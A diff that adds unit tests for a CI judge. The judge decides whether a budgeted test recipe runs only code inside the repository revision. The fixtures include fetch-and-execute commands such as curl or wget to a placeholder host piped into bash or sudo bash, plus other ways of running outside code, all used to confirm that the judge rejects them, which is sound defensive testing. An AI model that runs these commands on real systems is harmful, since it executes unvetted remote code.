+        for name, test_recipe in shapes.items():
+            with self.subTest(shape=name):
+                _github_shape(self.root, budget=60)
+                repo_mk = _repo_mk(test_recipe or "bash ops/validate-starters.sh")
+                repo_mk = repo_mk.replace(
+                    "repo-setup:\n\t@true", "repo-setup:\n\t" + setup
+                )
+                write(self.root, "Repo.mk", repo_mk)
+                decision = judge(self.root)
+                self.assertEqual("BUDGETED_FULL", decision.status, decision)
+                self.assertEqual(0, decision.exit_code, decision)
+
+
+class A1BudgetProvenanceRound3Tests(unittest.TestCase):
+    """Campaign ci-core-analyze-01 audit A1 round 3 at 07c5b93.
+
+    CTO ruling: a budget bounds time, never provenance. The provenance scan
+    at 07c5b93 still lets each recipe below run or load code from outside the
+    revision as BUDGETED_FULL exit 0. Only the budgeted path is asserted.
+    """
+
+    def setUp(self) -> None:
+        self._tmp = tempfile.TemporaryDirectory()
+        self.root = Path(self._tmp.name) / "repo"
+        self.root.mkdir()
+        outside = Path(self._tmp.name) / "outside"
+        outside.mkdir()
+        (outside / "run.sh").write_text("pytest\n", encoding="utf-8")
+        (self.root / "ops").mkdir()
+        (self.root / "ops" / "dirlink").symlink_to(outside)
+        write(self.root, "ops/ok.sh", "echo ok\n")
+
+    def tearDown(self) -> None:
+        self._tmp.cleanup()
+
+    def _assert_cases(self, cases: dict[str, tuple[str, str]]) -> None:
+        for name, (recipe, prelude) in cases.items():
+            with self.subTest(case=name):
+                _consumer(self.root, prelude + _repo_mk(recipe), budget=60)
+                decision = judge(self.root)
+                self.assertNotEqual("BUDGETED_FULL", decision.status, decision)
+                self.assertEqual(1, decision.exit_code, decision)
+
+    def test_a1_budget_keeps_wrapped_outside_execution_failing(self) -> None:
+        # timeout/stdbuf are not pass-through words; `nice -n 5` hides the
+        # command behind the option value.
+        self._assert_cases(
+            {
+                "timeout": ("timeout 60 bash ../outside/run.sh", ""),
+                "nice_n": ("nice -n 5 bash ../outside/run.sh", ""),
+                "stdbuf": ("stdbuf -oL bash ../outside/run.sh", ""),
+            }
+        )
+
+    def test_a1_budget_keeps_fetch_and_execute_variants_failing(self) -> None:
+        url = "https://example.invalid/x.sh"
+        self._assert_cases(
+            {
+                "curl_tee_bash": (f"curl -s {url} | tee x.sh | bash", ""),
+                "curl_sudo_E_bash": (f"curl -s {url} | sudo -E bash", ""),
+                "curl_download_then_run": (
+                    f"curl -so fetched.sh {url} && bash fetched.sh",
+                    "",
+                ),
+                "wget_download_then_run": (f"wget -q {url} && sh x.sh", ""),
+            }
+        )
+
+    def test_a1_budget_keeps_cd_into_a_symlink_leaving_the_revision_failing(
+        self,
+    ) -> None:
+        # _leaves_revision is lexical; ops/dirlink resolves outside.
+        self._assert_cases({"cd_symlink_dir": ("cd ops/dirlink && pytest", "")})
+
+    def test_a1_budget_keeps_subshell_cd_outside_failing(self) -> None:
+        self._assert_cases({"subshell_cd": ("(cd .. && pytest)", "")})
+
+    def test_a1_budget_keeps_outside_code_piped_or_found_into_a_shell_failing(
+        self,
+    ) -> None:
+        self._assert_cases(
+            {
+                "cat_pipe_bash": ("cat ../outside/run.sh | bash", ""),
+                "python_c_run_path": (
+                    'python3 -c "import runpy; '
+                    "runpy.run_path('/opt/elsewhere/x.py')\"",
+                    "",
+                ),
+                "find_exec_bash": (
+                    "find .. -name run.sh -exec bash {} \\;",
+                    "",
+                ),
+            }
+        )
+
+    def test_a1_budget_keeps_make_shell_function_outside_failing(self) -> None:
+        # $(shell ...) runs when make reads the Makefile, before any recipe.
+        self._assert_cases(
+            {
+                "shell_function": (
+                    "bash ops/ok.sh",
+                    "X := $(shell bash ../outside/run.sh)\n",
+                )
+            }
+        )
+
+
+class A1BudgetVariableRootedGuardTests(unittest.TestCase):
+    """Guard (must stay green), CTO ruling "narrowed provenance rule".
+
+    A path rooted at a variable other than HOME is undecidable for a static
+    judge and is ordinary phase content under a budget: .github's suites run
+    repository copies through $ORG_ROOT and $case_dir.
+    """
+
+    def test_a1_budget_admits_variable_rooted_repo_copies(self) -> None:
+        with tempfile.TemporaryDirectory() as tmp:
+            root = Path(tmp)
+            _consumer(root, _repo_mk("bash ops/validate-starters.sh"), budget=60)
+            write(
+                root,
+                "ops/validate-starters.sh",
+                "#!/usr/bin/env bash\n"
+                "set -euo pipefail\n"
+                'ORG_ROOT="$(pwd)"\n'
+                'case_dir="$(mktemp -d)"\n'
+                'cp -R ops "$case_dir/"\n'
+                'node "$ORG_ROOT/ops/x.js"\n'
+                'bash "$case_dir/ops/y.sh"\n'
+                "for t in tests/*.test.mjs; do\n"
+                '  if node "$t"; then echo "ok $t"; fi\n'
+                "done\n",
+            )
+            write(root, "ops/x.js", "console.log('x')\n")
+            write(root, "ops/y.sh", "echo y\n")
+            write(root, "tests/starter.test.mjs", "console.log('ok')\n")
+            decision = judge(root)
+            self.assertEqual("BUDGETED_FULL", decision.status, decision)
+            self.assertEqual(0, decision.exit_code, decision)
+
+    def test_a1_budget_admits_variable_rooted_node_and_vitest_in_the_recipe(
+        self,
+    ) -> None:
+        # Narrowed rule: a path rooted at a variable other than HOME is
+        # undecidable and accepted under a budget, in the recipe itself as in
+        # a script it follows. The node/vitest classifiers word an unresolved
+        # path "is not in the revision", which is not proof it is outside.
+        recipes = (
+            "node $${ORG_ROOT}/ops/x.js",
+            "node $$case_dir/ops/x.js",
+            "npx vitest run --config $$ORG_ROOT/vitest.config.mjs",
+        )
+        for recipe in recipes:
+            with self.subTest(recipe=recipe):
+                with tempfile.TemporaryDirectory() as tmp:
+                    root = Path(tmp)
+                    _consumer(root, _repo_mk(recipe), budget=60)
+                    write(root, "ops/x.js", "console.log('x')\n")
+                    decision = judge(root)
+                    self.assertEqual("BUDGETED_FULL", decision.status, decision)
+                    self.assertEqual(0, decision.exit_code, decision)
+
+
+class A1BudgetGitNetworkTests(unittest.TestCase):
+    """Campaign ci-core-analyze-01 audit A1, D3 decided STRICT by the master.
+
+    Under a budget, git clone, fetch, pull and submodule in the judged phase
+    (its recipes, make prerequisites and followed scripts) keep a failing
+    verdict. Clone is covered above; this covers the rest.
+    """
+
+    def test_a1_budget_never_admits_git_network_operations(self) -> None:
+        sha = "0123456789abcdef0123456789abcdef01234567"
+        cases = {
+            "fetch": ("git fetch origin main && pytest", None),
+            "pull": ("git pull && pytest", None),
+            "submodule": ("git submodule update --init && pytest", None),
+            "fetch_in_followed_script": (
+                "bash ops/fetch-composer.sh",
+                "#!/usr/bin/env bash\n"
+                "set -euo pipefail\n"
+                'repo="$(mktemp -d)"\n'
+                'git init -q "$repo"\n'
+                f'git -C "$repo" fetch --depth 1 origin {sha}\n',
+            ),
+        }
+        for name, (recipe, script) in cases.items():
+            with self.subTest(case=name):
+                with tempfile.TemporaryDirectory() as tmp:
+                    root = Path(tmp)
+                    _consumer(root, _repo_mk(recipe), budget=60)
+                    if script is not None:
+                        write(root, "ops/fetch-composer.sh", script)
+                    decision = judge(root)
+                    self.assertNotEqual("BUDGETED_FULL", decision.status, decision)
+                    self.assertEqual(1, decision.exit_code, decision)
+
+
+class A1BudgetHomeRootedVitestTests(unittest.TestCase):
+    """Campaign ci-core-analyze-01 final audit A1 at 4d35a36 (D2c).
+
+    A $HOME root is provably outside the revision. node keeps it failing under
+    a budget; vitest's --config/--dir/--root with a HOME-rooted value still
+    pass as BUDGETED_FULL (the ~ and absolute forms already fail).
+    """
+
+    def test_a1_budget_keeps_home_rooted_vitest_paths_failing(self) -> None:
+        recipes = (
+            "npx vitest run --config $$HOME/vitest.config.mjs",
+            "npx vitest run --config $${HOME}/vitest.config.mjs",
+            "npx vitest run --config ~/vitest.config.mjs",
+            "npx vitest run --config /opt/vitest.config.mjs",
+            "npx vitest run --dir $$HOME",
+            "npx vitest run --root $$HOME",
+        )
+        for recipe in recipes:
+            with self.subTest(recipe=recipe):
+                with tempfile.TemporaryDirectory() as tmp:
+                    root = Path(tmp)
+                    _consumer(root, _repo_mk(recipe), budget=60)
+                    decision = judge(root)
+                    self.assertNotEqual("BUDGETED_FULL", decision.status, decision)
+                    self.assertEqual(1, decision.exit_code, decision)
+
+
+class A1BudgetRunnerLauncherTests(unittest.TestCase):
+    """Campaign ci-core-analyze-01 final audit A1 round 7 at a4a592f (D2c).
+
+    55b2095 fails a test runner's outside path options (-c, --rootdir, ...)
+    when pytest is the command word or behind a node launcher, but not when
+    the same pytest runs as `python -m pytest` or `uv run pytest`.
+    """
+
+    def test_a1_budget_keeps_outside_runner_options_failing_behind_python_m(
+        self,
+    ) -> None:
+        recipes = (
+            "pytest -c ../outside/pytest.ini tests",
+            "python -m pytest -c $$HOME/pytest.ini tests",
+            "python3 -m pytest --rootdir=$$HOME tests",
+            "python3 -m pytest -c ../outside/pytest.ini tests",
+            "uv run pytest -c /opt/pytest.ini tests",
+        )
+        for recipe in recipes:
+            with self.subTest(recipe=recipe):
+                with tempfile.TemporaryDirectory() as tmp:
+                    root = Path(tmp)
+                    _consumer(root, _repo_mk(recipe), budget=60)
+                    bounded_test(root)
+                    decision = judge(root)
+                    self.assertNotEqual("BUDGETED_FULL", decision.status, decision)
+                    self.assertEqual(1, decision.exit_code, decision)
+
+    def test_a1_guard_inside_runner_options_stay_budgeted_full(self) -> None:
+        recipes = (
+            "python -m pytest -c pytest.ini tests",
+            "uv run pytest -rA tests",
+            "python3 -m pytest --rootdir=$$ORG_ROOT tests",
+        )
+        for recipe in recipes:
+            with self.subTest(recipe=recipe):
+                with tempfile.TemporaryDirectory() as tmp:
+                    root = Path(tmp)
+                    _consumer(root, _repo_mk(recipe), budget=60)
+                    bounded_test(root)
+                    write(root, "pytest.ini", "[pytest]\n")
+                    decision = judge(root)
+                    self.assertEqual("BUDGETED_FULL", decision.status, decision)
+                    self.assertEqual(0, decision.exit_code, decision)
+
+
+# Audit A1 round 8: the runner-option provenance class, swept in one matrix.
+# (runner invocation, its path-valued options, the launchers that run it)
+_A1_PY_PREFIXES = (
+    "",
+    "uv run ",
+    "poetry run ",
+    "pipenv run ",
+    "env ",
+    "timeout 60 ",
+    "nice -n 5 ",
+    "stdbuf -oL ",
+    "sudo ",
+)
+_A1_NODE_PREFIXES = (
+    "",
+    "npx ",
+    "npx --yes ",
+    "pnpm exec ",
+    "yarn ",
+    "bunx ",
+    "env ",
+    "timeout 60 ",
+    "nice -n 5 ",
+    "stdbuf -oL ",
+    "sudo ",
+)
+_A1_WRAPPERS = ("", "env ", "timeout 60 ", "nice -n 5 ", "stdbuf -oL ", "sudo ")
+_A1_RUNNERS = (
+    # name, invocations, prefixes, (long options), (short options)
+    (
+        "pytest",
+        ("pytest", "python -m pytest", "python3 -m pytest"),
+        _A1_PY_PREFIXES,
+        ("--config-file", "--rootdir", "--confcutdir"),
+        ("-c",),
+    ),
+    ("pytest-uvx", ("uvx pytest",), ("",), ("--config-file", "--rootdir"), ("-c",)),
+    (
+        "unittest",
+        ("python -m unittest discover", "python3 -m unittest discover"),
+        _A1_PY_PREFIXES,
+        ("--start-directory", "--top-level-directory"),
+        ("-s", "-t"),
+    ),
+    (
+        "vitest",
+        ("vitest run",),
+        _A1_NODE_PREFIXES,
+        ("--config", "--dir", "--root"),
+        ("-c", "-r"),
+    ),
+    (
+        "jest",
+        ("jest",),
+        _A1_NODE_PREFIXES,
+        ("--config", "--rootDir", "--roots"),
+        ("-c",),
+    ),
+    (
+        "mocha",
+        ("mocha",),
+        _A1_NODE_PREFIXES,
+        ("--config", "--require", "--file"),
+        ("-r",),
+    ),
+    ("node-test", ("node --test",), _A1_WRAPPERS, ("--require", "--import"), ("-r",)),
+)
+# Values that provably leave the revision (D2c) and guard values that do not.
+_A1_OUTSIDE_VALUES = (
+    "$$HOME/x.cfg",
+    "$${HOME}/x.cfg",
+    "$(HOME)/x.cfg",
+    "~/x.cfg",
+    "/opt/elsewhere/x.cfg",
+    "../outside/x.cfg",
+)
+_A1_INSIDE_VALUES = ("cfg/x.cfg", "$$ORG_ROOT/x.cfg")
+
+
+def _a1_matrix_cells() -> list[tuple[str, bool]]:
+    cells: list[tuple[str, bool]] = []
+    for _name, invocations, prefixes, longs, shorts in _A1_RUNNERS:
+        for invocation in invocations:
+            for prefix in prefixes:
+                for value in _A1_OUTSIDE_VALUES + _A1_INSIDE_VALUES:
+                    outside = value in _A1_OUTSIDE_VALUES
+                    forms = [f"{o} {value}" for o in longs + shorts]
+                    forms += [f"{o}={value}" for o in longs]
+                    for form in forms:
+                        cells.append((f"{prefix}{invocation} {form}", outside))
+    return cells
+
+
+class A1RunnerOptionProvenanceMatrixTests(unittest.TestCase):
+    """Campaign ci-core-analyze-01 audit A1 round 8 at 32460e9 (D2c, crit. 15/16).
+
+    Every runner the judge classifies x every launcher or wrapper that runs it
+    x every path-valued option (`--opt value`, `--opt=value`, short `-o value`)
+    x value. Under a budget an outside value ($HOME roots, ~, absolute, literal
+    ..) must fail; an in-revision or $ORG_ROOT value must stay BUDGETED_FULL.
+    The assertion lists every wrong cell.
+    """
+
+    def test_a1_runner_option_provenance_matrix(self) -> None:
+        wrong: list[str] = []
+        cells = _a1_matrix_cells()
+        with tempfile.TemporaryDirectory() as tmp:
+            root = Path(tmp)
+            bounded_test(root)
+            write(root, "cfg/x.cfg", "\n")
+            for recipe, outside in cells:
+                _consumer(root, _repo_mk(recipe), budget=60)
+                decision = judge(root)
+                if outside:
+                    ok = decision.status != "BUDGETED_FULL" and decision.exit_code == 1
+                else:
+                    ok = decision.status == "BUDGETED_FULL" and decision.exit_code == 0
+                if not ok:
+                    expect = "fail" if outside else "BUDGETED_FULL"
+                    wrong.append(f"{recipe!r}: want {expect}, got {decision.status}")
+        self.assertGreater(len(cells), 1000)
+        self.assertEqual([], wrong, f"{len(wrong)}/{len(cells)} wrong cells")
 
 
 if __name__ == "__main__":
